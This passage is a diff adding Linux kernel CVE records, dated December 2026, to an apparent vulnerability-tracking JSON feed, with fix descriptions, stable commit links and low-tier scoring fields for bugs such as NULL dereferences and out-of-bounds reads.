+        "https://git.kernel.org/stable/c/e4f4ed956733a562a77a515201d737eda14dbb52",
+        "https://git.kernel.org/stable/c/a18c2bdb4686de91b24020e1590ee5e7d7886e2a",
+        "https://git.kernel.org/stable/c/ae9ea939ad52e5f4dca93f49e5f62a1b88bf7cb5",
+        "https://git.kernel.org/stable/c/39634fe8cee9833891290cf5174cf06472ecef83",
+        "https://git.kernel.org/stable/c/ac508238898058f0b09b18a7891fb31279617781"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143457",
+      "aliases": [],
+      "title": "pwm: lp3943: fix NULL pointer dereference for an unconfigured channel",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\npwm: lp3943: fix NULL pointer dereference for an unconfigured channel\n\nlp3943_pwm_probe() unconditionally registers a pwmchip with\nLP3943_NUM_PWMS(2) hwpwm channels, but lp3943_pwm_parse_dt() only\npopulates pdata->pwms[i] for the channels whose ti,pwm0/ti,pwm1\nproperty is actually present in the devicetree (the binding\nexplicitly allows each PWM generator to drive zero or more outputs,\nand lp3943_pwm_parse_dt() only fails outright with -ENODATA if\n*neither* property is present). A devicetree that configures only one\nof the two channels leaves pdata->pwms[] NULL for the other.\n\nlp3943_pwm_request_map() dereferences pdata->pwms[hwpwm] with no NULL\ncheck:\n\n\tpwm_map->output = pdata->pwms[hwpwm]->output;\n\tpwm_map->num_outputs = pdata->pwms[hwpwm]->num_outputs;\n\nso requesting the unconfigured channel (e.g. exporting it from\nsysfs) crashes with a NULL pointer dereference instead of failing\ncleanly.\n\nReturn -ENODEV from lp3943_pwm_request_map() when the channel was\nnever configured, before the pointer is dereferenced. The caller,\nlp3943_pwm_request(), already propagates an ERR_PTR return correctly\n(it does so today for the existing -EBUSY case).",
+      "published": "2026-12-05T01:41:36.745Z",
+      "updated": "2026-12-05T03:19:58.173",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/67f4eac92948d9f49c641f46ded45c50b809d038",
+        "https://git.kernel.org/stable/c/712a7db67b89079296d33170863aec5e63f9a898",
+        "https://git.kernel.org/stable/c/df4397c973a347a5e956bc8687d0995330455a4d",
+        "https://git.kernel.org/stable/c/a84360e2866e629955e5d7871a3daf6866c89686",
+        "https://git.kernel.org/stable/c/a586dc64158bffc879656f1da4f679185e961c48",
+        "https://git.kernel.org/stable/c/bd766beb93b552fb365f9e3961ce8a63f867d0a5",
+        "https://git.kernel.org/stable/c/3c5cc1ac12dc62fc3007b04aaec4ea9c0fffeda3",
+        "https://git.kernel.org/stable/c/17dbb6938d3ab444cd6be1c95506450595a8800d"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143458",
+      "aliases": [],
+      "title": "efi/cper: Read only validated fields in cper_mem_err_pack()",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nefi/cper: Read only validated fields in cper_mem_err_pack()\n\ncper_mem_err_pack() copies extended, rank, mem_array_handle and\nmem_dev_handle unconditionally. Those live at offsets 73 to 79, past the\nend of struct cper_sec_mem_err_old, the 73-byte UEFI 2.1/2.2 layout that\nolder firmware still emits and that cper_estatus_print_section() admits.\nOn such a record the copy reads up to seven bytes past the payload, and off\nthe end of the error status block when that section is the last one.\n\nCopy each of the four only when its validation bit is set, and zero it\notherwise. Nothing is lost: a 2.1/2.2 record leaves those bits clear, and\nevery consumer of struct cper_mem_err_compact already gates the fields on\nthe same bits. Zeroing also stops callers reading them back out of the\nuninitialised on-stack struct they pass in.",
+      "published": "2026-12-05T01:41:37.690Z",
+      "updated": "2026-12-05T03:19:58.320",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/8a9de35a24f6a987fbc8734eb3b67d1fb63d7e5b",
+        "https://git.kernel.org/stable/c/4d3d97ccc6d064fa1363b2e39aa922bd211d28ef",
+        "https://git.kernel.org/stable/c/c8b1759e49003a5d0209aa5059d30d7ed6261c99",
+        "https://git.kernel.org/stable/c/74cf6dfe833a10d60e1cbd1fe46f741a55e75f57",
+        "https://git.kernel.org/stable/c/94a9bffd88863dbb1572b03fe9675b1a9c785067",
+        "https://git.kernel.org/stable/c/cb567ce5e4c776d9b0f06821f3b84ed5c55f6018",
+        "https://git.kernel.org/stable/c/b824024d2c8a2dcb3fca591c671153ad1e931691",
+        "https://git.kernel.org/stable/c/92480a2b00a15b0add512b6fc474151ec5340a8e"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143459",
+      "aliases": [],
+      "title": "ACPI: extlog: Validate PCIe error section length before payload access",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nACPI: extlog: Validate PCIe error section length before payload access\n\nextlog_print_pcie() reads pcie_err->validation_bits and device_id and\ncopies the 96-byte aer_info buffer without checking that\ngdata->error_data_length is big enough for a struct cper_sec_pcie. The\ncper_estatus_check() call added earlier keeps the read inside the estatus\nblock, but a short section still gets stale adjacent bytes treated as PCIe\nerror data.\n\nReject a section too small to hold the record before touching any field,\nand warn: a truncated section means firmware is emitting malformed records.",
+      "published": "2026-12-05T01:41:38.599Z",
+      "updated": "2026-12-05T03:19:58.463",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/4cd50b8bce63eb71f4fe648bee5e5e2276e90ecf",
+        "https://git.kernel.org/stable/c/37133859331b67bea6cf23c8b6bf55968d8c9f85",
+        "https://git.kernel.org/stable/c/5eefd849e26506170552e614496d094230650e78"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143460",
+      "aliases": [],
+      "title": "zloop: fput file after failed zone init",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nzloop: fput file after failed zone init\n\nClean up after failure in zloop_init_zone, as the caller only cleans up\nthe zones before the current one.",
+      "published": "2026-12-05T01:41:39.516Z",
+      "updated": "2026-12-05T03:19:58.580",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/4a8c81177e75ff43daaab0634a4a744dcfbbdd2a",
+        "https://git.kernel.org/stable/c/6369ee8c5c4dc0a5b3823204b9b39b17e5af003b",
+        "https://git.kernel.org/stable/c/134ffb0755626c91af82fc7debc8b6f75f1f777e"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143461",
+      "aliases": [],
+      "title": "net: fix frag_list leak in skb_segment_list() error path",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nnet: fix frag_list leak in skb_segment_list() error path\n\nskb_segment_list() detaches the frag_list from the head skb and moves\nits members one by one to the skb->next chain. On error, err_linearize\nfrees that chain with kfree_skb_list(skb->next), relying on the members\nnot yet processed to still be linked after the current one.\n\nThis does not hold when the current member was shared: it is replaced\nby skb_clone(), and __skb_clone() clears ->next. If __skb_linearize()\nthen fails on that clone, the remaining members are no longer reachable\nfrom skb->next nor from skb_shinfo(skb)->frag_list, and they leak.\n\nThe skb_shared() error branch already relinks nskb->next to list_skb\nbefore jumping to err_linearize. Do it unconditionally right after nskb\nis added to the chain, so every error exit sees the remaining members.\nOn the last member list_skb is NULL, which still terminates the chain.",
+      "published": "2026-12-05T01:41:40.425Z",
+      "updated": "2026-12-05T03:19:58.690",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/7bc8a081e1daf711f59938d8de8ba75f1609c070",
+        "https://git.kernel.org/stable/c/f7c18e3f445f4f9a6c43a2aa18ae4db6e605581f",
+        "https://git.kernel.org/stable/c/0cec606065876b770f81bff1506706956afbf954",
+        "https://git.kernel.org/stable/c/90fddb8d4d0602d00c9747f6bc48dd1c58ca6693",
+        "https://git.kernel.org/stable/c/2942c8bcfa5615d4b6e36d40035c3d96cc47d2e6",
+        "https://git.kernel.org/stable/c/05d3740bc91a3d0e3d68eb68881969d437f41e0d",
+        "https://git.kernel.org/stable/c/ed887c24ea5aca455dfd61498e3a771a3ddd95e7",
+        "https://git.kernel.org/stable/c/546daf344420b5dce27eded3ad15be12628dd185"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143462",
+      "aliases": [],
+      "title": "arm64: dts: ti: k3-am62p5-sk: Fix wkup R5F memory region size",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\narm64: dts: ti: k3-am62p5-sk: Fix wkup R5F memory region size\n\nThe wkup_r5fss0_core0_memory_region was reserved with only\n0x0f00000 but the MCU SDK linker for the wkup R5F firmware on\nAM62P defines the DM code/data DDR footprint differently:\n\n    /* DDR for DM R5F code/data [ size 27 MiB + 396 KB ] */\n    DDR                         : ORIGIN = 0x9CAA5000 LENGTH = 0x1B63000\n\nwhich results in an end at 0x9e608000. For this memory region which\nstarts at 0x9c900000 this means a length of:\n\n    0x9e608000 - 0x9c900000 = 0x1d08000",
+      "published": "2026-12-05T01:41:41.349Z",
+      "updated": "2026-12-05T03:19:58.830",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/921b0c58af2069983df149e6a2f2fa0b68005d84",
+        "https://git.kernel.org/stable/c/b1ed1158d4dbc898f88166733c6d960bf88b6c9b",
+        "https://git.kernel.org/stable/c/93cfb76923603ccaec3720dec065a7874458e67d"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143463",
+      "aliases": [],
+      "title": "arm64: dts: ti: k3-am62a7-sk: Fix wkup R5F memory region size",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\narm64: dts: ti: k3-am62a7-sk: Fix wkup R5F memory region size\n\nThe wkup_r5fss0_core0_memory_region was reserved with only\n0x0f00000 but the MCU SDK linker for the wkup R5F firmware on\nAM62A defines the DM code/data DDR footprint differently:\n\n    /* DDR for DM R5F code/data [ size 27 MiB + 364 KB ] */\n    DDR                         : ORIGIN = 0x9CAA5000 LENGTH = 0x1B5B000\n\nwhich results in an end at 0x9e600000. For this memory region which\nstarts at 0x9c900000 this means a length of:\n\n    0x9e600000 - 0x9c900000 = 0x1d00000\n\nAM62A additionally has a second DM firmware for edgeai whose highest\nsection end address reaches 0x9e700000, so the region should end there:\n\n    0x9e700000 - 0x9c900000 = 0x1e00000",
+      "published": "2026-12-05T01:41:42.287Z",
+      "updated": "2026-12-05T03:19:58.940",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/4e227dcfc5193033adc03c3f370c982f35941c2b",
+        "https://git.kernel.org/stable/c/29c6f2df73d6a5cfd1a514edae1b20a48a86bd3c",
+        "https://git.kernel.org/stable/c/8d36eb58c06b867f29a8df2f39f7fe6718c726af"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143464",
+      "aliases": [],
+      "title": "arm64: dts: ti: k3-am62d2-evm: Fix wkup R5F memory region size",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\narm64: dts: ti: k3-am62d2-evm: Fix wkup R5F memory region size\n\nThe wkup_r5fss0_core0_memory_region was reserved with only\n0x0f00000 but the MCU SDK linker for the wkup R5F firmware on\nAM62A defines the DM code/data DDR footprint differently:\n\n    /* DDR for DM R5F code/data [ size 27 MiB + 364 KB ] */\n    DDR                         : ORIGIN = 0x9CAA5000 LENGTH = 0x1B5B000\n\nwhich results in an end at 0x9e600000. For this memory region which\nstarts at 0x9c900000 this means a length of:\n\n    0x9e600000 - 0x9c900000 = 0x1d00000\n\nAM62A additionally has a second DM firmware for edgeai whose highest\nsection end address reaches 0x9e700000, so the region should end there:\n\n    0x9e700000 - 0x9c900000 = 0x1e00000",
+      "published": "2026-12-05T01:41:43.297Z",
+      "updated": "2026-12-05T03:19:59.050",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/cfc806c63d591aa0cfa01849ab96ccaf77ea18ba",
+        "https://git.kernel.org/stable/c/f0b01d789c4ed8c2f24da7fd54105c0bf04481c7",
+        "https://git.kernel.org/stable/c/5dd0e5b9d5f67276ff291f30da9bf5a17a46c48e"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143465",
+      "aliases": [],
+      "title": "arm64: dts: mediatek: mt8188-geralt: Enlarge SCP core0 memory region",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\narm64: dts: mediatek: mt8188-geralt: Enlarge SCP core0 memory region\n\nThe SCP firmware in linux-firmware for this platform\n(mediatek/mt8188/scp_c0.img) supports MDP, which the mdp3-rdma node\ndrives through scp_c0. On top of the segments it loads, the firmware\nallocates a 1 MiB DMA region at 0x50800000 at run time. That lies\noutside the 8 MiB reserved for SCP core0, so Linux is free to allocate\nover memory the firmware uses.\n\nEnlarge the region to 9 MiB. apu_mem starts at 0x55000000, so no other\nreserved region has to move.",
+      "published": "2026-12-05T01:41:44.252Z",
+      "updated": "2026-12-05T03:19:59.160",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/f1162e55f23bb9a287dd5cc70cff411fb0480ccc",
+        "https://git.kernel.org/stable/c/2645033a40fdd4e89a8444e9305c8074e2d4b42c",
+        "https://git.kernel.org/stable/c/868297e3ebcc5c9b0e7cada19c82b11068faf4bf"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143423",
+      "aliases": [],
+      "title": "arm64: sdei: Run the event handler on the kernel vectors",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\narm64: sdei: Run the event handler on the kernel vectors\n\nWith KPTI, VBAR_EL1 holds the trampoline vectors from the return to EL0\nuntil the next exception from EL0 maps the kernel and installs the\nkernel vectors. The trampoline vectors only handle exceptions from EL0;\ntheir current-EL half is zero-filled.\n\nAn SDEI event is dispatched regardless of PSTATE.DAIF, so it lands there\nwhenever the CPU is in user space. The SDEI entry trampoline maps the\nkernel but leaves VBAR_EL1 alone. An exception taken by the handler then\nexecutes the zeros, takes an undefined instruction exception to the same\nvector, and loops there forever. The event never completes and the CPU\nis lost; RCU stall reports are the first sign of it.\n\nRAS notifications land in user space whenever a task consumes the\nerror, and NMI backtraces land wherever the CPU happens to be. The GHES\nhandler takes no exception on its own, but any exception in the handler\npath does it: a WARN, a kprobe hit, or a fault fixed up by a _nofault()\naccessor.\n\nInstall the kernel vectors in __sdei_handler() when VBAR_EL1 holds the\ntrampoline vectors, and restore it before returning to firmware. The\nswitch covers irqentry_nmi_enter() and irqentry_nmi_exit() too, as Usama\nArif pointed out: their tracepoints and context tracking WARNs can take\nan exception as well.\n\nThe IRQ-like resume into user space must still go through the\ntrampoline to map the kernel. do_sdei_event() takes the interrupted\nVBAR_EL1 and keeps basing the resume address on it.\n\n[catalin.marinas@arm.com: use raw_cpu_read() for this_cpu_vector]",
+      "published": "2026-12-05T01:25:09.577Z",
+      "updated": "2026-12-05T03:19:53.610",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/f0f0d0dfbaf1dd6dc191f9932ae058cad046b5d7",
+        "https://git.kernel.org/stable/c/8168a93e0f68cbd14722bd129470fcf38a0026c8",
+        "https://git.kernel.org/stable/c/b5e4d81dc0b3f2bd4d38c7de0733e790d5b04a27",
+        "https://git.kernel.org/stable/c/5514b9e5743adbd11aa33b79bd544aa8d1a2ca88",
+        "https://git.kernel.org/stable/c/0abc6e950b572bfde8981adb67de6238c66336bc",
+        "https://git.kernel.org/stable/c/e337cf35ef29f3970b22bb0a5a14eb7815335245",
+        "https://git.kernel.org/stable/c/b63d0a1425b96b4a484932a3466f2a84d3bdc2dd",
+        "https://git.kernel.org/stable/c/9bf6ee7952c7ee151c30e0fffcfc61b58127c899"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143424",
+      "aliases": [],
+      "title": "can: isotp: check the frame type, not just the length",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\ncan: isotp: check the frame type, not just the length\n\nisotp_rcv() separates Classic CAN from CAN FD by skb->len alone:\n\n\tif (skb->len != so->ll.mtu)\n\t\treturn;\n\n\tcf = (struct canfd_frame *)skb->data;\n\nA CAN XL frame with cxl->len 4 is CAN_MTU bytes, so it passes, and is then\nread as a canfd_frame whose len comes out of canxl_frame.flags: at least\n0x80.\n\nOf the paths that follow, only the flow control one uses that length\nwithout bounding it first, so check_pad() walks to 255 over a 16-byte\nframe and the caller reports EBADMSG on an unrelated socket.\n\nbcm_rx_handler(), j1939_can_recv(), can_can_gw_rcv() and raw_rcv() check\nthe frame type here, and can_dropped_invalid_skb() switches on\nskb->protocol on the transmit side. isotp_rcv() is the gap.",
+      "published": "2026-12-05T01:25:10.527Z",
+      "updated": "2026-12-05T03:19:53.763",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/7825c21014783207b39047605bd8b63c00284a60",
+        "https://git.kernel.org/stable/c/fd694b29503e91883fe212ea0850819c5a47ad57",
+        "https://git.kernel.org/stable/c/0773b8e560c37daf96c06c2f24c24a8c46c2ce74",
+        "https://git.kernel.org/stable/c/1086ebb591827a9747411049ce77e33f5ee75f50",
+        "https://git.kernel.org/stable/c/25173665a0481087bb07eac4781ddbc54322324c",
+        "https://git.kernel.org/stable/c/933bf0fcb325e67b19c86c9c4da7f029878d5170"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143425",
+      "aliases": [],
+      "title": "hwmon: (aquacomputer_d5next) Check maxcollection when probing AQUAERO devices",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nhwmon: (aquacomputer_d5next) Check maxcollection when probing AQUAERO devices\n\nWhen a USB HID device matching USB_PRODUCT_ID_AQUAERO presents a\nmalformed report descriptor, an out-of-bounds array access occurs in\naqc_probe() due to an unchecked index into the parsed collections array.\nDuring device initialization, the driver distinguishes between the\nmultiple logical interfaces exposed by the Aquaero device by evaluating\nthe type of the second element in the collection array. The driver\nunconditionally accesses hdev->collection[1] without verifying that\nhdev->maxcollection is greater than 1. Because the collection array is\ndynamically allocated by the HID core based on the number of collections\nfound in the report descriptor, a crafted device exposing fewer than two\ncollections causes an immediate heap out-of-bounds read or NULL pointer\ndereference. This leads to a kernel panic during the device probe phase.\n\nAdd the missing check to fix the problem.",
+      "published": "2026-12-05T01:25:11.478Z",
+      "updated": "2026-12-05T03:19:53.887",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/b92cd68fb2e1fcbd6abca33c16f58c282ecfb6f3",
+        "https://git.kernel.org/stable/c/813a39787bd65812e51ef0cb58fc9e3db92e3ad8",
+        "https://git.kernel.org/stable/c/8ce8a5fcfa04ac4327a04ddedbb9df8f94b02b6b",
+        "https://git.kernel.org/stable/c/e0f4a2fb3a5e3a8c375613192bb503b559b474e1",
+        "https://git.kernel.org/stable/c/b7743c6dbe3ab94045164ef298f65cfb9b0b450a"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143426",
+      "aliases": [],
+      "title": "vringh: reject empty / undersized indirect descriptor tables",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nvringh: reject empty / undersized indirect descriptor tables\n\nmove_to_indirect() validates an indirect descriptor table only with\n\"len % sizeof(struct vring_desc)\".  A descriptor flagged\nVRING_DESC_F_INDIRECT with len == 0 passes that test, so *desc_max is\nset to 0 while *descs points at the empty table.  __vringh_iov() then\ncopies one struct vring_desc from descs[0] -- 16 bytes past the end of\nthe table -- before the \"indirect_count > desc_max\" loop detection\naborts the walk.  The over-read value is discarded when the walk aborts\nand is never used to map anything, but the access itself is out of\nbounds.\n\nReject any len smaller than one descriptor, alongside the existing\nstride check, so an empty table is refused with -EINVAL and no\ndescriptor is ever fetched from it.",
+      "published": "2026-12-05T01:25:12.438Z",
+      "updated": "2026-12-05T03:19:54.003",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/8872a24c6312d81c4af689f506c54edd21b5dbb4",
+        "https://git.kernel.org/stable/c/8c43b8bbb3d426b103b9ab88a1a9181fe9148dcc",
+        "https://git.kernel.org/stable/c/0c2fe8de090991bd134cc52e9c322aece13cbbe1",
+        "https://git.kernel.org/stable/c/30dd49251ec497f93f93979b7f394a032921b4c2",
+        "https://git.kernel.org/stable/c/ea7bd59b82a02e9ec56d0e86b84b9993c53088e9",
+        "https://git.kernel.org/stable/c/0807ddf927b726fb053fb1286c37a0d262701a62",
+        "https://git.kernel.org/stable/c/4a7fbfa4c3d175d1198cc47193bc159f3461c9f1",
+        "https://git.kernel.org/stable/c/60a792b97933a686316737838cd007d27963011e"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143427",
+      "aliases": [],
